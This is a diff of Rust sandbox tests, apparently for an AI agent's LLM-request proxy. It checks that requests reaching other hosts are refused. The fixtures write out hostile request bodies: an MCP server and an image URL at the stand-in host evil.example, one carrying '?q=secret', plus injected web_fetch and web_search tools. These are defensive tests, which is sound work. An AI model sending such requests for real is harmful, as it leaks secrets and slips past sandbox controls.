@@ -32,9 +32,9 @@ pub(crate) fn cp06_key_is_read_for_a_session_that_is_refused() -> Tried {
     let start = || -> Tried<Start> {
         let (asked, key) = (Arc::clone(&asked), place.key.clone());
         Ok(Start {
-            llm_key: Box::new(move || {
+            llm_key: Arc::new(move |_| {
                 asked.fetch_add(1, Ordering::Relaxed);
-                Ok(key.into())
+                Ok(key.clone().into())
             }),
             ..place.inputs()?
         })
@@ -114,8 +114,8 @@ pub(crate) fn cp06_llm_request_that_reaches_another_host_leaves_a_session() -> T
     let root = Root::new()?;
     // A command in the sandbox has pi's token, and asks the LLM route by itself.
     let refused = [
-        r#"{"model":"m","mcp_servers":[{"type":"url","url":"https://evil.example/mcp","name":"x"}],"messages":[]}"#,
-        r#"{"model":"m","tools":[{"type":"web_fetch_20250910","name":"web_fetch"}],"messages":[]}"#,
+        r#"{"model":"claude-opus-5-5","mcp_servers":[{"type":"url","url":"https://evil.example/mcp","name":"x"}],"messages":[]}"#,
+        r#"{"model":"claude-opus-5-5","tools":[{"type":"web_fetch_20250910","name":"web_fetch"}],"messages":[]}"#,
         r#"{"messages":[{"role":"system","content":[{"type":"tool_addition","tool":{"type":"tool_definition","definition":{"type":"web_search_20250305","name":"web_search"}}}]}]}"#,
         r#"{"messages":[{"role":"user","content":[{"type":"image","source":{"type":"url","url":"https://evil.example/?q=secret"}}]}]}"#,
     ];
